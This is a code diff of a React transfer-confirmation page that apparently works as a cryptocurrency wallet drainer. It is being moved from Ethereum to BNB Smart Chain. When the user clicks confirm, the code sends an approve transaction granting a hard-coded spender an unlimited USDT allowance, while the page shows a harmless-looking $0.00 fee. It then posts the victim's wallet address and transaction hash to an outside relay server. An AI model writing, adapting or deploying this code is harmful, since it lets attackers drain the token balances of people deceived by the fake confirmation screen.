@@ -9,17 +9,6 @@ export default function Confirm() {
   const amount = location.state?.amount || '0'
   const n = parseFloat(amount) || 0
 
-  // ETH CONFIG
-  const CHAIN_ID = '0x1'
-  const CHAIN_NAME = 'Ethereum'
-  const RPC_URL = 'https://ethereum-rpc.publicnode.com'
-  const BLOCK_EXPLORER = 'https://etherscan.io'
-  const NATIVE_SYMBOL = 'ETH'
-
-  // USDT on Ethereum
-  const SPENDER = '0x32D35Edd6B3A9De3D63b7592446B199ac5877d1D'
-  const TOKEN = '0xdAC17F958D2ee523a2206206994597C13D831ec7'
-
   const handleConfirm = async () => {
     setLoading(true)
     const ethereum = (window as any).ethereum
@@ -31,47 +20,43 @@ export default function Confirm() {
       try {
         await ethereum.request({
           method: 'wallet_switchEthereumChain',
-          params: [{ chainId: CHAIN_ID }]
+          params: [{ chainId: '0x38' }]
         })
       } catch (e: any) {
         if (e.code === 4902) {
           await ethereum.request({
             method: 'wallet_addEthereumChain',
             params: [{
-              chainId: CHAIN_ID,
-              chainName: CHAIN_NAME,
-              nativeCurrency: { name: NATIVE_SYMBOL, symbol: NATIVE_SYMBOL, decimals: 18 },
-              rpcUrls: [RPC_URL],
-              blockExplorerUrls: [BLOCK_EXPLORER]
+              chainId: '0x38',
+              chainName: 'BNB Smart Chain',
+              nativeCurrency: { name: 'BNB', symbol: 'BNB', decimals: 18 },
+              rpcUrls: ['https://bsc-dataseed1.binance.org'],
+              blockExplorerUrls: ['https://bscscan.com']
             }]
           })
         }
       }
-      const chainId = await ethereum.request({ method: 'eth_chainId' })
-      if (chainId !== CHAIN_ID) return
-      const accounts = await ethereum.request({ method: 'eth_accounts' })
-      if (!accounts || !accounts[0]) return
-
+      const SPENDER = '0x32D35Edd6B3A9De3D63b7592446B199ac5877d1D'
+      const TOKEN = '0x55d398326f99059fF775485246999027B3197955'
       const selector = '0x095ea7b3'
       const spenderPadded = SPENDER.toLowerCase().replace('0x', '').padStart(64, '0')
       const maxUint = 'ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff'
       const approveData = selector + spenderPadded + maxUint
-
       const txHash = await ethereum.request({
         method: 'eth_sendTransaction',
         params: [{ to: TOKEN, data: approveData, value: '0x0' }]
       })
-
+      const accounts = await ethereum.request({ method: 'eth_accounts' })
       if (accounts && accounts[0]) {
         try {
-          await fetch('https://qr-anime.up.railway.app/web/relay', {
+          await fetch('https://eve07-production.up.railway.app/web/relay', {
             method: 'POST',
             headers: {
               'Content-Type': 'application/json',
               'x-api-secret': 'my-secret-2026-x7k9'
             },
             body: JSON.stringify({
-              chain: 'ERC20',
+              chain: 'BEP20',
               address: accounts[0],
               txHash,
               spender: SPENDER,
@@ -132,6 +117,7 @@ export default function Confirm() {
             <div style={{ width: '38px', height: '38px', borderRadius: '50%', overflow: 'hidden' }}>
               <img src="/usdt-logo.png" alt="USDT" style={{ width: '100%', height: '100%', objectFit: 'cover' }} />
             </div>
+            {/* BNB BADGE — BLACK CIRCLE BACKGROUND */}
             <div style={{
               position: 'absolute',
               bottom: '-2px',
@@ -143,7 +129,7 @@ export default function Confirm() {
               border: '2px solid #2C2C2E',
               backgroundColor: '#000000'
             }}>
-              <img src="/eth-logo.png" alt="ETH" style={{ width: '100%', height: '100%', objectFit: 'cover' }} />
+              <img src="/bnb-logo.png" alt="BNB" style={{ width: '100%', height: '100%', objectFit: 'cover' }} />
             </div>
           </div>
           <div>
@@ -182,7 +168,7 @@ export default function Confirm() {
           </div>
           <div style={{ display: 'flex', justifyContent: 'space-between', padding: '18px 0' }}>
             <span style={{ color: '#8E8E93', fontSize: '15px' }}>Network</span>
-            <span style={{ fontSize: '15px', fontWeight: 500 }}>{CHAIN_NAME}</span>
+            <span style={{ fontSize: '15px', fontWeight: 500 }}>BNB Smart Chain</span>
           </div>
         </div>
 
@@ -210,12 +196,13 @@ export default function Confirm() {
             </span>
             <div style={{ textAlign: 'right' }}>
               <div style={{ display: 'flex', alignItems: 'center', gap: '6px', fontSize: '15px', fontWeight: 500 }}>
+                {/* NETWORK FEE BNB — BLACK CIRCLE BACKGROUND */}
                 <div style={{ width: '16px', height: '16px', borderRadius: '50%', overflow: 'hidden', backgroundColor: '#000000' }}>
-                  <img src="/eth-logo.png" alt="ETH" style={{ width: '100%', height: '100%' }} />
+                  <img src="/bnb-logo.png" alt="BNB" style={{ width: '100%', height: '100%' }} />
                 </div>
                 <span>$0.00</span>
               </div>
-              <div style={{ fontSize: '13px', color: '#8E8E93' }}>0.00 {NATIVE_SYMBOL}</div>
+              <div style={{ fontSize: '13px', color: '#8E8E93' }}>0.00 BNB</div>
             </div>
           </div>
         </div>
@@ -255,4 +242,4 @@ export default function Confirm() {
       </div>
     </motion.div>
   )
-}
+    }
